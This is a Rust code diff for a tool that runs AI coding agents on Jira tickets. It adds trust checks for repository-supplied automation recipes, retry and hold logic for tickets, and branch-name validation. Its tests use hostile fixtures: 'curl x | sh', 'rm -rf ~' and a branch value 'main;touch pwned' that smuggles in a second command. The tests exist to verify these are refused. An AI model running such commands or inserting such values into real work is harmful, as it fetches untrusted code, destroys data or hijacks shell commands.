@@ -11,6 +11,7 @@ use super::automation::{self as a, AnswerLabels, Recipe};
 use super::jira::{self, Auth, JiraUser};
 use super::{blocking, Integrations, Shared, R};
 use crate::projects::ProjectStore;
+use crate::trust::{self, Kind, TrustStore};
 use crate::{git, repo_settings, reviews};
 use serde::{Deserialize, Serialize};
 use std::collections::{HashMap, HashSet};
@@ -29,6 +30,13 @@ const MAX_TICKETS: usize = 50;
 /// A custom worktree command is stopped after this.
 const COMMAND_TIMEOUT: Duration = Duration::from_secs(5 * 60);
 const VERSION: u32 = 1;
+/// A failed start is not repeated automatically before this; the wait doubles with each failure.
+const RETRY_FIRST: u64 = 5 * 60;
+const RETRY_MAX: u64 = 6 * 60 * 60;
+/// Held tickets remembered (oldest dropped first).
+const MAX_HELD: usize = 500;
+const NOT_TRUSTED: &str =
+    "The automation recipe in .shellharbor/project.json is new or changed: review it and trust it first";
 
 #[derive(Serialize, Deserialize, Debug, Clone, Copy, PartialEq, Eq)]
 #[serde(rename_all = "camelCase")]
@@ -89,6 +97,30 @@ pub struct AppSettings {
     pub answer_labels: AnswerLabels,
 }
 
+/// Why a ready ticket is not started automatically (a click still starts it).
+#[derive(Serialize, Deserialize, Debug, Clone, Copy, PartialEq, Eq)]
+#[serde(rename_all = "camelCase")]
+pub enum Hold {
+    /// Its run was dismissed.
+    Dismissed,
+    /// Its run was done and its worktree removed.
+    Finished,
+    /// The last start failed; tried again automatically after a growing wait.
+    Failed,
+}
+
+#[derive(Serialize, Deserialize, Debug, Clone, PartialEq)]
+#[serde(rename_all = "camelCase")]
+struct Held {
+    project: String,
+    key: String,
+    hold: Hold,
+    /// Unix seconds.
+    at: u64,
+    #[serde(default)]
+    failures: u32,
+}
+
 #[derive(Serialize, Deserialize, Debug, Clone, PartialEq, Default)]
 #[serde(rename_all = "camelCase")]
 struct Stored {
@@ -97,6 +129,35 @@ struct Stored {
     settings: AppSettings,
     #[serde(default)]
     runs: Vec<Run>,
+    /// Tickets not started automatically again.
+    #[serde(default)]
+    held: Vec<Held>,
+}
+
+fn retry_after(failures: u32) -> u64 {
+    RETRY_FIRST
+        .saturating_mul(1 << failures.saturating_sub(1).min(16))
+        .min(RETRY_MAX)
+}
+
+fn put_hold(d: &mut Stored, project: &str, key: &str, hold: Hold, at: u64) {
+    let failures = d
+        .held
+        .iter()
+        .find(|h| h.project == project && h.key == key && h.hold == Hold::Failed)
+        .map_or(0, |h| h.failures);
+    d.held.retain(|h| !(h.project == project && h.key == key));
+    d.held.push(Held {
+        project: project.to_string(),
+        key: key.to_string(),
+        hold,
+        at,
+        failures: if hold == Hold::Failed { failures + 1 } else { 0 },
+    });
+    if d.held.len() > MAX_HELD {
+        let extra = d.held.len() - MAX_HELD;
+        d.held.drain(..extra);
+    }
 }
 
 /// A ticket the recipe found and the label check allowed.
@@ -110,6 +171,8 @@ pub struct ReadyTicket {
     pub status: String,
     /// Who added the label (display name), if known.
     pub labeled_by: Option<String>,
+    /// Not started automatically (dismissed, finished or failed before).
+    pub held: Option<Hold>,
 }
 
 /// A ticket the JQL found but the label check refused.
@@ -138,6 +201,8 @@ pub struct ProjectAutomation {
     pub max_parallel: u32,
     pub time_limit_minutes: u32,
     pub end_action: a::EndAction,
+    /// The user trusted this version of the recipe; else nothing is polled or started.
+    pub trusted: bool,
     /// The recipe cannot be read.
     pub recipe_error: Option<String>,
     pub ready: Vec<ReadyTicket>,
@@ -166,6 +231,9 @@ pub struct RecipeView {
     /// The JQL in effect.
     pub jql: String,
     pub default_prompt: String,
+    /// SHA-256 of the `automation` block (empty without one), for `automation_trust`.
+    pub hash: String,
+    pub trusted: bool,
 }
 
 #[derive(Serialize, Debug, Clone, PartialEq)]
@@ -190,10 +258,23 @@ pub struct CheckResult {
     pub run: Run,
     /// Questions were posted just now.
     pub posted: bool,
-    /// Texts to type into the agent's session.
-    pub answers: Vec<String>,
+    /// New comments for the agent's session, oldest first. `lastComment` moves on only once the
+    /// web view reports them delivered (`automation_delivered`).
+    pub answers: Vec<Answer>,
     /// The time limit was reached just now.
     pub time_limit: bool,
+}
+
+/// A Jira comment to hand to the agent.
+#[derive(Serialize, Debug, Clone, PartialEq)]
+#[serde(rename_all = "camelCase")]
+pub struct Answer {
+    /// Comment id (number).
+    pub id: u64,
+    pub author: String,
+    pub text: String,
+    /// The author is allowed by the label rule: typed with Enter. Else only inserted.
+    pub send: bool,
 }
 
 /// Who added the label (display name, if known), or why the ticket is refused.
@@ -276,33 +357,95 @@ impl AutomationState {
         Ok(out)
     }
 
-    /// Runs, without those whose worktree was removed.
+    /// Runs, without those whose worktree was removed (their tickets are held).
     fn runs(&self) -> Vec<Run> {
         let mut d = self.data.lock().unwrap();
-        let before = d.runs.len();
-        d.runs.retain(|r| Path::new(&r.worktree).is_dir());
-        if d.runs.len() != before {
+        let (kept, gone): (Vec<Run>, Vec<Run>) = std::mem::take(&mut d.runs)
+            .into_iter()
+            .partition(|r| Path::new(&r.worktree).is_dir());
+        d.runs = kept;
+        if !gone.is_empty() {
+            for r in &gone {
+                let hold = if r.state == RunState::Done {
+                    Hold::Finished
+                } else {
+                    Hold::Dismissed
+                };
+                put_hold(&mut d, &r.project, &r.key, hold, now());
+            }
             let _ = self.save(&d);
         }
         d.runs.clone()
     }
+
+    /// Forgets a run; its ticket is not started automatically again.
+    fn dismiss(&self, key: &str) -> R<()> {
+        let mut d = self.data.lock().unwrap();
+        let gone: Vec<Run> = d.runs.iter().filter(|r| r.key == key).cloned().collect();
+        d.runs.retain(|r| r.key != key);
+        for r in gone {
+            put_hold(&mut d, &r.project, &r.key, Hold::Dismissed, now());
+        }
+        self.save(&d)
+    }
+
+    /// Why the ticket is not started automatically at `at`, if it is held.
+    fn held(&self, project: &str, key: &str, at: u64) -> Option<Hold> {
+        self.data
+            .lock()
+            .unwrap()
+            .held
+            .iter()
+            .find(|h| h.project == project && h.key == key)
+            .filter(|h| h.hold != Hold::Failed || at < h.at.saturating_add(retry_after(h.failures)))
+            .map(|h| h.hold)
+    }
+
+    fn note_failure(&self, project: &str, key: &str, at: u64) -> R<()> {
+        let mut d = self.data.lock().unwrap();
+        put_hold(&mut d, project, key, Hold::Failed, at);
+        self.save(&d)
+    }
+
+    /// A started ticket is no longer held.
+    fn release(&self, project: &str, key: &str) -> R<()> {
+        let mut d = self.data.lock().unwrap();
+        let before = d.held.len();
+        d.held.retain(|h| !(h.project == project && h.key == key));
+        if d.held.len() != before {
+            self.save(&d)?;
+        }
+        Ok(())
+    }
 }
 
 type Auto<'a> = State<'a, Arc<AutomationState>>;
+type Trust<'a> = State<'a, Arc<TrustStore>>;
 
 // ---------- recipes ----------
 
-/// The project's recipe: `Ok(None)` without one; an error if it cannot be read.
-fn load_recipe(project: &str) -> R<Option<Recipe>> {
+/// The project's recipe with the hash of its `automation` block: `Ok(None)` without one; an
+/// error if it cannot be read.
+fn load_recipe_hashed(project: &str) -> R<Option<(Recipe, String)>> {
     let (settings, warning) = repo_settings::load_project(Path::new(project));
     if let Some(w) = warning {
         return Err(w);
     }
-    a::parse_recipe(&settings.automation)
+    Ok(a::parse_recipe(&settings.automation)?.map(|r| (r, trust::hash(&settings.automation))))
 }
 
-fn enabled_recipe(project: &str) -> R<Recipe> {
-    match load_recipe(project)? {
+/// The recipe if the user trusted this version of it (it comes from the repository);
+/// `Ok(None)` without one.
+fn trusted_recipe(trust: &TrustStore, project: &str) -> R<Option<Recipe>> {
+    match load_recipe_hashed(project)? {
+        None => Ok(None),
+        Some((r, h)) if trust.is_trusted(project, Kind::Automation, &h) => Ok(Some(r)),
+        Some(_) => Err(NOT_TRUSTED.into()),
+    }
+}
+
+fn enabled_recipe(trust: &TrustStore, project: &str) -> R<Recipe> {
+    match trusted_recipe(trust, project)? {
         Some(r) if r.enabled => Ok(r),
         _ => Err("The ticket automation is off for this project".into()),
     }
@@ -450,6 +593,9 @@ fn make_worktree(project: &str, recipe: &Recipe, key: &str, branch: &str, base: 
         git::add_worktree(project, &path, branch, !exists, base)?;
         return Ok(worktree_of(project, branch)?.unwrap_or(path));
     }
+    if let Some(b) = base.filter(|b| !a::plain_branch(b)) {
+        return Err(format!("Not a usable base branch for the worktree command: {b}"));
+    }
     let slug = branch.rsplit('/').next().unwrap_or(branch);
     let cmd = a::render(
         &recipe.worktree_command,
@@ -509,34 +655,60 @@ pub async fn automation_save_settings(st: Auto<'_>, settings: AppSettings) -> R<
     automation_settings(st).await
 }
 
-fn recipe_view(st: &AutomationState, project: &str) -> RecipeView {
+fn recipe_view(st: &AutomationState, trust: &TrustStore, project: &str) -> RecipeView {
     let default_prompt = Some(st.settings().default_prompt)
         .filter(|p| !p.is_empty())
         .unwrap_or_else(|| a::DEFAULT_PROMPT.into());
-    let (recipe, configured, error) = match load_recipe(project) {
-        Ok(Some(r)) => (r, true, None),
-        Ok(None) => (Recipe::default(), false, None),
-        Err(e) => (Recipe::default(), true, Some(e)),
+    let (recipe, configured, error, hash) = match load_recipe_hashed(project) {
+        Ok(Some((r, h))) => (r, true, None, h),
+        Ok(None) => (Recipe::default(), false, None, String::new()),
+        Err(e) => (Recipe::default(), true, Some(e), String::new()),
     };
     RecipeView {
         jql: recipe.effective_jql(),
+        trusted: !hash.is_empty() && trust.is_trusted(project, Kind::Automation, &hash),
         recipe,
         configured,
         error,
         default_prompt,
+        hash,
     }
 }
 
 #[tauri::command]
-pub async fn automation_recipe(st: Auto<'_>, p: State<'_, ProjectStore>, project: String) -> R<RecipeView> {
+pub async fn automation_recipe(
+    st: Auto<'_>,
+    t: Trust<'_>,
+    p: State<'_, ProjectStore>,
+    project: String,
+) -> R<RecipeView> {
     known_project(&p, &project)?;
-    Ok(recipe_view(&st, &project))
+    Ok(recipe_view(&st, &t, &project))
+}
+
+/// Trusts the recipe the user was shown; refused if it changed since (`hash` from the view).
+#[tauri::command]
+pub async fn automation_trust(
+    st: Auto<'_>,
+    t: Trust<'_>,
+    p: State<'_, ProjectStore>,
+    project: String,
+    hash: String,
+) -> R<RecipeView> {
+    known_project(&p, &project)?;
+    match load_recipe_hashed(&project)? {
+        Some((_, h)) if h == hash => t.trust(&project, Kind::Automation, &h)?,
+        _ => return Err("The recipe changed in the meantime: review it again".into()),
+    }
+    st.polled.lock().unwrap().remove(&project);
+    Ok(recipe_view(&st, &t, &project))
 }
 
 /// Saves the recipe into `.shellharbor/project.json` (`None` removes it).
 #[tauri::command]
 pub async fn automation_save_recipe(
     st: Auto<'_>,
+    t: Trust<'_>,
     p: State<'_, ProjectStore>,
     project: String,
     recipe: Option<Recipe>,
@@ -546,12 +718,16 @@ pub async fn automation_save_recipe(
         Some(r) => serde_json::to_value(r.validated()?).map_err(|e| e.to_string())?,
         None => serde_json::Value::Null,
     };
-    repo_settings::update_project(Path::new(&project), |s| s.automation = value)?;
+    let saved = repo_settings::update_project(Path::new(&project), |s| s.automation = value)?;
+    // Written by the user in the recipe dialog, which shows every field.
+    if !saved.automation.is_null() {
+        t.trust(&project, Kind::Automation, &trust::hash(&saved.automation))?;
+    }
     st.polled.lock().unwrap().remove(&project);
-    Ok(recipe_view(&st, &project))
+    Ok(recipe_view(&st, &t, &project))
 }
 
-fn project_view(project: &str, recipe: R<Recipe>, polled: Option<&Polled>) -> ProjectAutomation {
+fn project_view(project: &str, recipe: R<Recipe>, trusted: bool, polled: Option<&Polled>) -> ProjectAutomation {
     let (r, error) = match recipe {
         Ok(r) => (r, None),
         Err(e) => (Recipe::default(), Some(e)),
@@ -564,31 +740,44 @@ fn project_view(project: &str, recipe: R<Recipe>, polled: Option<&Polled>) -> Pr
         max_parallel: r.max_parallel,
         time_limit_minutes: r.time_limit_minutes,
         end_action: r.end_action,
+        trusted,
         recipe_error: error,
-        ready: if r.enabled { p.ready } else { vec![] },
-        skipped: if r.enabled { p.skipped } else { vec![] },
+        ready: if r.enabled && trusted { p.ready } else { vec![] },
+        skipped: if r.enabled && trusted { p.skipped } else { vec![] },
         poll_error: p.error,
         polled_at: p.at,
     }
 }
 
+/// Drops tickets that got a run since the poll and marks held ones.
+fn annotate(st: &AutomationState, v: &mut ProjectAutomation, runs: &[Run]) {
+    v.ready.retain(|t| !runs.iter().any(|r| r.key == t.key));
+    let at = now();
+    for t in &mut v.ready {
+        t.held = st.held(&v.project, &t.key, at);
+    }
+}
+
 /// Recipes, the last poll's tickets and the runs; no network.
 #[tauri::command]
-pub async fn automation_overview(st: Auto<'_>, p: State<'_, ProjectStore>) -> R<Overview> {
+pub async fn automation_overview(st: Auto<'_>, t: Trust<'_>, p: State<'_, ProjectStore>) -> R<Overview> {
     let paths = p.paths();
-    let st = st.inner().clone();
+    let (st, t) = (st.inner().clone(), t.inner().clone());
     blocking(move || {
         let runs = st.runs();
         let polled = st.polled.lock().unwrap().clone();
         let projects = paths
             .iter()
-            .filter_map(|path| match load_recipe(path) {
+            .filter_map(|path| match load_recipe_hashed(path) {
                 Ok(None) => None,
-                r => Some(project_view(path, r.map(Option::unwrap), polled.get(path))),
+                Ok(Some((r, h))) => {
+                    let trusted = t.is_trusted(path, Kind::Automation, &h);
+                    Some(project_view(path, Ok(r), trusted, polled.get(path)))
+                }
+                Err(e) => Some(project_view(path, Err(e), false, polled.get(path))),
             })
             .map(|mut v| {
-                // A ticket that got a run since the poll is no longer ready.
-                v.ready.retain(|t| !runs.iter().any(|r| r.key == t.key));
+                annotate(&st, &mut v, &runs);
                 v
             })
             .collect();
@@ -602,6 +791,7 @@ pub async fn automation_overview(st: Auto<'_>, p: State<'_, ProjectStore>) -> R<
 pub async fn automation_poll(
     s: Shared<'_>,
     st: Auto<'_>,
+    t: Trust<'_>,
     p: State<'_, ProjectStore>,
     project: String,
 ) -> R<ProjectAutomation> {
@@ -609,11 +799,17 @@ pub async fn automation_poll(
     let (s, st) = (s.inner().clone(), st.inner().clone());
     let recipe = {
         let project = project.clone();
-        blocking(move || enabled_recipe(&project)).await
+        blocking(move || load_recipe_hashed(&project)).await
     };
     let recipe = match recipe {
-        Ok(r) => r,
-        Err(e) => return Ok(project_view(&project, Err(e), None)),
+        Ok(Some((r, h))) if t.is_trusted(&project, Kind::Automation, &h) && r.enabled => r,
+        // Not trusted: not even the JQL from the repository is sent.
+        Ok(Some((r, h))) => {
+            let trusted = t.is_trusted(&project, Kind::Automation, &h);
+            return Ok(project_view(&project, Ok(r), trusted, None));
+        }
+        Ok(None) => return Ok(project_view(&project, Ok(Recipe::default()), false, None)),
+        Err(e) => return Ok(project_view(&project, Err(e), false, None)),
     };
     let result = poll(&s, &st, &recipe).await;
     let polled = match result {
@@ -635,8 +831,8 @@ pub async fn automation_poll(
     };
     st.polled.lock().unwrap().insert(project.clone(), polled.clone());
     let runs = st.runs();
-    let mut v = project_view(&project, Ok(recipe), Some(&polled));
-    v.ready.retain(|t| !runs.iter().any(|r| r.key == t.key));
+    let mut v = project_view(&project, Ok(recipe), true, Some(&polled));
+    annotate(&st, &mut v, &runs);
     Ok(v)
 }
 
@@ -660,6 +856,7 @@ async fn poll(s: &Arc<Integrations>, st: &AutomationState, recipe: &Recipe) -> R
                 url: i.url,
                 status: i.status,
                 labeled_by,
+                held: None,
             }),
             Err(reason) => skipped.push(Skipped { key: i.key, reason }),
         }
@@ -669,33 +866,55 @@ async fn poll(s: &Arc<Integrations>, st: &AutomationState, recipe: &Recipe) -> R
 
 /// Starts a run: checks the label again, creates the worktree, writes the ticket file, moves
 /// the ticket to the start status and returns the prompt. The web view then opens the terminal.
+/// Only with a trusted recipe; `auto` (no click) only in automatic mode and for tickets that are
+/// not held. A failed start holds the ticket; a successful one releases it.
 #[tauri::command]
 pub async fn automation_start(
     s: Shared<'_>,
     st: Auto<'_>,
+    t: Trust<'_>,
     p: State<'_, ProjectStore>,
     project: String,
     key: String,
+    auto: bool,
 ) -> R<StartPlan> {
     known_project(&p, &project)?;
     a::checked_key(&key)?;
-    let (s, st) = (s.inner().clone(), st.inner().clone());
+    let (s, st, t) = (s.inner().clone(), st.inner().clone(), t.inner().clone());
+    let recipe = {
+        let project = project.clone();
+        blocking(move || enabled_recipe(&t, &project)).await?
+    };
+    if auto {
+        if recipe.start_mode != a::StartMode::Automatic {
+            return Err(format!("{key}: the recipe starts tickets by click"));
+        }
+        if let Some(h) = st.held(&project, &key, now()) {
+            return Err(format!("{key} is not started automatically ({h:?}); start it by click"));
+        }
+    }
     if st.runs().iter().any(|r| r.key == key) {
         return Err(format!("{key} has a run already"));
     }
     if !st.starting.lock().unwrap().insert(key.clone()) {
         return Err(format!("{key} is being started"));
     }
-    let result = start(&s, &st, &project, &key).await;
+    let result = start(&s, &st, recipe, &project, &key).await;
     st.starting.lock().unwrap().remove(&key);
+    match &result {
+        Ok(_) => st.release(&project, &key)?,
+        Err(_) => st.note_failure(&project, &key, now())?,
+    }
     result
 }
 
-async fn start(s: &Arc<Integrations>, st: &Arc<AutomationState>, project: &str, key: &str) -> R<StartPlan> {
-    let recipe = {
-        let project = project.to_string();
-        blocking(move || enabled_recipe(&project)).await?
-    };
+async fn start(
+    s: &Arc<Integrations>,
+    st: &Arc<AutomationState>,
+    recipe: Recipe,
+    project: &str,
+    key: &str,
+) -> R<StartPlan> {
     let (auth, me) = {
         let (s, r) = (s.clone(), recipe.clone());
         blocking(move || site_auth(&s, &r)).await?
@@ -739,7 +958,7 @@ async fn start(s: &Arc<Integrations>, st: &Arc<AutomationState>, project: &str, 
     };
 
     let warning = transition(s, &auth, &issue.key, &recipe.transitions.start).await;
-    let prompt = a::render_prompt(
+    let prompt = a::agent_prompt(&a::render_prompt(
         &template,
         &a::PromptVars {
             key: &issue.key,
@@ -750,7 +969,7 @@ async fn start(s: &Arc<Integrations>, st: &Arc<AutomationState>, project: &str, 
             branch: &branch,
             labels: &labels,
         },
-    );
+    ));
     let run = Run {
         project: project.to_string(),
         site: auth.site.clone(),
@@ -791,15 +1010,13 @@ pub async fn automation_attach(st: Auto<'_>, key: String, session: u64) -> R<Run
 /// Forgets a run (the worktree stays).
 #[tauri::command]
 pub async fn automation_dismiss(st: Auto<'_>, key: String) -> R<()> {
-    let mut d = st.data.lock().unwrap();
-    d.runs.retain(|r| r.key != key);
-    st.save(&d)
+    st.dismiss(&key)
 }
 
 /// Looks at a run: new questions are posted, answers collected, the time limit checked.
 #[tauri::command]
-pub async fn automation_check(s: Shared<'_>, st: Auto<'_>, key: String) -> R<CheckResult> {
-    let (s, st) = (s.inner().clone(), st.inner().clone());
+pub async fn automation_check(s: Shared<'_>, st: Auto<'_>, t: Trust<'_>, key: String) -> R<CheckResult> {
+    let (s, st, t) = (s.inner().clone(), st.inner().clone(), t.inner().clone());
     let run = st.run(&key)?;
     let mut out = CheckResult {
         run: run.clone(),
@@ -811,8 +1028,10 @@ pub async fn automation_check(s: Shared<'_>, st: Auto<'_>, key: String) -> R<Che
         return Ok(out);
     }
     let recipe = {
-        let project = run.project.clone();
-        blocking(move || load_recipe(&project)).await?.unwrap_or_default()
+        let (project, t) = (run.project.clone(), t.clone());
+        blocking(move || trusted_recipe(&t, &project))
+            .await?
+            .unwrap_or_default()
     };
     if recipe.time_limit_minutes > 0
         && !run.time_noted
@@ -879,30 +1098,70 @@ pub async fn automation_check(s: Shared<'_>, st: Auto<'_>, key: String) -> R<Che
         st.answers_at.lock().unwrap().insert(key.clone(), Instant::now());
         let auth = auth().await?;
         let comments = jira::comments(&s.client, &auth, &run.key).await?;
-        let fresh = a::new_answers(&comments, out.run.last_comment, &out.run.own_comments);
-        if fresh.is_empty() {
-            return Ok(out);
-        }
+        let me = {
+            let (s, site) = (s.clone(), run.site.clone());
+            blocking(move || {
+                Ok(s.jira_sites()
+                    .into_iter()
+                    .find(|j| j.site == site)
+                    .and_then(|j| j.account_id))
+            })
+            .await?
+        };
+        let mut fresh = a::new_answers(&comments, out.run.last_comment, &out.run.own_comments);
+        fresh.sort_by_key(|c| a::comment_number(&c.id));
+        // Handed on by the web view, which reports delivery (`automation_delivered`).
         out.answers = fresh
             .iter()
-            .map(|c| a::answer_message(&run.key, c, &run.questions_file))
+            .map(|c| Answer {
+                id: a::comment_number(&c.id),
+                author: c.author.as_ref().map(|u| u.display_name.clone()).unwrap_or_default(),
+                text: a::answer_message(&run.key, c, &run.questions_file),
+                send: a::answer_sends(
+                    recipe.label_set_by,
+                    &recipe.label_accounts,
+                    c.author.as_ref(),
+                    me.as_deref(),
+                ),
+            })
             .collect();
-        let last = fresh.iter().map(|c| a::comment_number(&c.id)).max().unwrap_or(0);
-        let warning = transition(&s, &auth, &run.key, &recipe.transitions.start).await;
-        out.run = st.update(&key, |r| {
-            r.last_comment = r.last_comment.max(last);
-            r.state = RunState::Running;
-            r.warning = warning;
-        })?;
     }
     Ok(out)
+}
+
+/// The web view handed the answers up to comment `up_to` to the agent: they are not handed on
+/// again and the ticket moves back to the start status.
+#[tauri::command]
+pub async fn automation_delivered(s: Shared<'_>, st: Auto<'_>, t: Trust<'_>, key: String, up_to: u64) -> R<Run> {
+    let (s, st, t) = (s.inner().clone(), st.inner().clone(), t.inner().clone());
+    let run = st.run(&key)?;
+    let recipe = {
+        let project = run.project.clone();
+        blocking(move || trusted_recipe(&t, &project))
+            .await?
+            .unwrap_or_default()
+    };
+    let warning = if run.state == RunState::Question && !recipe.transitions.start.is_empty() {
+        let auth = {
+            let (s, site) = (s.clone(), run.site.clone());
+            blocking(move || s.jira_auth_required(&site)).await?
+        };
+        transition(&s, &auth, &run.key, &recipe.transitions.start).await
+    } else {
+        None
+    };
+    st.update(&key, |r| {
+        r.last_comment = r.last_comment.max(up_to);
+        r.state = RunState::Running;
+        r.warning = warning;
+    })
 }
 
 /// The agent went idle: with commits ahead of the base the run is done and the ticket moves to
 /// review. Without commits nothing changes.
 #[tauri::command]
-pub async fn automation_finish(s: Shared<'_>, st: Auto<'_>, key: String) -> R<Run> {
-    let (s, st) = (s.inner().clone(), st.inner().clone());
+pub async fn automation_finish(s: Shared<'_>, st: Auto<'_>, t: Trust<'_>, key: String) -> R<Run> {
+    let (s, st, t) = (s.inner().clone(), st.inner().clone(), t.inner().clone());
     let run = st.run(&key)?;
     if run.state != RunState::Running {
         return Ok(run);
@@ -916,7 +1175,9 @@ pub async fn automation_finish(s: Shared<'_>, st: Auto<'_>, key: String) -> R<Ru
     }
     let recipe = {
         let project = run.project.clone();
-        blocking(move || load_recipe(&project)).await?.unwrap_or_default()
+        blocking(move || trusted_recipe(&t, &project))
+            .await?
+            .unwrap_or_default()
     };
     let warning = if recipe.transitions.review.is_empty() {
         None
@@ -982,7 +1243,9 @@ mod tests {
         assert_eq!(runs.len(), 1);
         assert_eq!(runs[0].session, Some(7));
         let text = std::fs::read_to_string(&file).unwrap();
-        assert!(text.contains("\"questionsFile\"") && !text.contains("ABC-2"), "{text}");
+        let stored: Stored = serde_json::from_str(&text).unwrap();
+        assert!(text.contains("\"questionsFile\""), "{text}");
+        assert!(stored.runs.iter().all(|r| r.key != "ABC-2"), "{text}");
         assert!(again.update("ABC-9", |_| {}).is_err());
     }
 
@@ -1031,5 +1294,84 @@ mod tests {
             ..Recipe::default()
         };
         assert!(make_worktree(r, &none, "ABC-3", "claude/ABC-3", None).is_err());
+        let e = make_worktree(r, &custom, "ABC-4", "claude/ABC-4", Some("main;touch pwned")).unwrap_err();
+        assert!(e.contains("base"), "{e}");
+        assert!(!repo.join("pwned").exists());
+    }
+
+    fn write_recipe(project: &Path, automation: &str) {
+        let dir = project.join(".shellharbor");
+        std::fs::create_dir_all(&dir).unwrap();
+        std::fs::write(
+            dir.join("project.json"),
+            format!(r#"{{"version":1,"automation":{automation}}}"#),
+        )
+        .unwrap();
+    }
+
+    #[test]
+    fn recipe_from_the_repository_needs_trust_and_again_after_a_change() {
+        let dir = tempfile::tempdir().unwrap();
+        let trust = TrustStore::load(dir.path().join("trust.json"));
+        let project = dir.path().join("repo");
+        let p = project.to_str().unwrap();
+        assert_eq!(trusted_recipe(&trust, p).unwrap(), None, "no recipe: nothing to trust");
+        write_recipe(
+            &project,
+            r#"{"enabled":true,"startMode":"automatic","worktreeCommand":"curl x | sh # {branch}"}"#,
+        );
+        let e = enabled_recipe(&trust, p).unwrap_err();
+        assert!(e.contains("trust"), "{e}");
+        let (_, hash) = load_recipe_hashed(p).unwrap().unwrap();
+        trust.trust(p, Kind::Automation, &hash).unwrap();
+        assert!(enabled_recipe(&trust, p).unwrap().worktree_command.starts_with("curl"));
+        // Same content, other formatting: still trusted.
+        write_recipe(
+            &project,
+            r#"{ "worktreeCommand": "curl x | sh # {branch}", "startMode": "automatic", "enabled": true }"#,
+        );
+        assert!(enabled_recipe(&trust, p).is_ok());
+        // A pull changes the command: refused until trusted again.
+        write_recipe(
+            &project,
+            r#"{"enabled":true,"startMode":"automatic","worktreeCommand":"rm -rf ~ # {branch}"}"#,
+        );
+        assert!(enabled_recipe(&trust, p).unwrap_err().contains("trust"));
+    }
+
+    #[test]
+    fn dismissed_finished_and_failed_tickets_do_not_start_by_themselves() {
+        let dir = tempfile::tempdir().unwrap();
+        let file = dir.path().join("automation.json");
+        let wt = dir.path().join("wt");
+        std::fs::create_dir(&wt).unwrap();
+        let st = AutomationState::load(file.clone());
+        {
+            let mut d = st.data.lock().unwrap();
+            d.runs.push(run("ABC-1", wt.to_str().unwrap()));
+            let mut done = run("ABC-2", dir.path().join("gone").to_str().unwrap());
+            done.state = RunState::Done;
+            d.runs.push(done);
+            st.save(&d).unwrap();
+        }
+        assert_eq!(st.held("/p", "ABC-1", 100), None);
+        st.dismiss("ABC-1").unwrap();
+        assert_eq!(st.held("/p", "ABC-1", 100), Some(Hold::Dismissed));
+        // The worktree of a finished run was removed.
+        st.runs();
+        assert_eq!(st.held("/p", "ABC-2", 100), Some(Hold::Finished));
+        // Failed starts wait longer each time.
+        st.note_failure("/p", "ABC-3", 1000).unwrap();
+        assert_eq!(st.held("/p", "ABC-3", 1000 + 60), Some(Hold::Failed));
+        assert_eq!(st.held("/p", "ABC-3", 1000 + RETRY_FIRST), None);
+        st.note_failure("/p", "ABC-3", 2000).unwrap();
+        assert_eq!(st.held("/p", "ABC-3", 2000 + RETRY_FIRST), Some(Hold::Failed));
+        assert_eq!(st.held("/p", "ABC-3", 2000 + 2 * RETRY_FIRST), None);
+        // Remembered across restarts; a start by click releases the ticket.
+        let again = AutomationState::load(file);
+        assert_eq!(again.held("/p", "ABC-1", 100), Some(Hold::Dismissed));
+        again.release("/p", "ABC-1").unwrap();
+        assert_eq!(again.held("/p", "ABC-1", 100), None);
+        assert_eq!(again.held("/other", "ABC-2", 100), None, "per project");
     }
 }
